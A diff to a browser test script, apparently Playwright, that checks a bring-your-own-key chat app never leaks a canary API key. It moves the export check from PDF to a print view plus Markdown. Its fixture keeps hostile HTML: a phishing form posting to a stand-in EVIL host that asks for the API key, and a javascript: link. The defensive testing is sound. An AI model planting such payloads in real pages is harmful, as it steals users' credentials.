@@ -1,7 +1,7 @@
 // Step K (v1.6, Phase 10) client key canaries: a fake API key is typed into the BYOK box and
 // every client flow that touches it runs (picker steps, key_rejected, streaming, Stop, retry,
 // edit/regenerate, an answer full of hostile HTML and
-// links, This device only, PDF export, Delete everything). Then every place the key
+// links, This device only, export, Delete everything). Then every place the key
 // could end up is scanned. The key may appear only in the body of a request to the Worker
 // origin — never in a URL, never sent to another host, never stored, logged or rendered.
 //
@@ -48,6 +48,22 @@ const HOSTILE_HTML =
   `<form action="${EVIL}/phish"><input name="k" placeholder="Re-enter your API key"><button>Verify</button></form>` +
   `<a class="chip" href="javascript:window.__pwned='link'">javascript chip</a>` +
   `<a class="chip" href="https://www.google.com/search?q=mitochondria">real chip</a>`
+
+// v2.0: the export is a print view (the browser's own dialog prints it). Stands in for the
+// dialog, so the view stays up to be read; resolves with its HTML, then closes it.
+async function printView(page) {
+  await page.evaluate(() => {
+    window.__prints = 0
+    window.print = () => window.__prints++
+  })
+  await page.getByRole('button', { name: 'Export', exact: true }).click()
+  await page.getByRole('menuitem', { name: /PDF/ }).click()
+  await page.waitForFunction(() => window.__prints > 0, null, { timeout: 120_000 })
+  const html = await page.locator('[data-print-view]').evaluate((el) => el.outerHTML)
+  await page.evaluate(() => window.dispatchEvent(new Event('afterprint')))
+  await page.locator('[data-print-view]').waitFor({ state: 'detached', timeout: 10_000 })
+  return html
+}
 
 function textPdf(lines) {
   const stream = `BT /F1 14 Tf 72 720 Td 18 TL ${lines.map((l) => `(${l}) Tj T*`).join(' ')} ET`
@@ -342,12 +358,19 @@ async function main() {
     check(sent === 0, `This device only sent ${sent} Worker requests`)
   })
 
-  let pdfBytes = Buffer.alloc(0)
-  await flow('PDF export', async () => {
+  let exportBytes = Buffer.alloc(0)
+  await flow('export: print view and Markdown', async () => {
     await closeSettings(page)
-    const [download] = await Promise.all([page.waitForEvent('download', { timeout: 30_000 }), page.getByRole('button', { name: 'Export as PDF' }).click()])
-    pdfBytes = fs.readFileSync(await download.path())
-    return { bytes: pdfBytes.length }
+    const html = await printView(page)
+    const [download] = await Promise.all([
+      page.waitForEvent('download', { timeout: 30_000 }),
+      (async () => {
+        await page.getByRole('button', { name: 'Export', exact: true }).click()
+        await page.getByRole('menuitem', { name: /Markdown/ }).click()
+      })(),
+    ])
+    exportBytes = Buffer.concat([Buffer.from(html), fs.readFileSync(await download.path())])
+    return { bytes: exportBytes.length }
   })
 
   // ---- scan everything ----
@@ -434,7 +457,7 @@ async function main() {
   for (const line of consoleLines) scan('console', line)
   for (const e of pageErrors) scan('page errors', e)
   scan('Web Worker postMessage', (await page.evaluate(() => window.__pm)).join('\n'))
-  scan('PDF export bytes', pdfBytes.toString('latin1'))
+  scan('export (print view and Markdown)', exportBytes.toString('latin1'))
 
   // Network: the key may be in the body of a request to the Worker origin, nowhere else.
   let keyBodies = 0
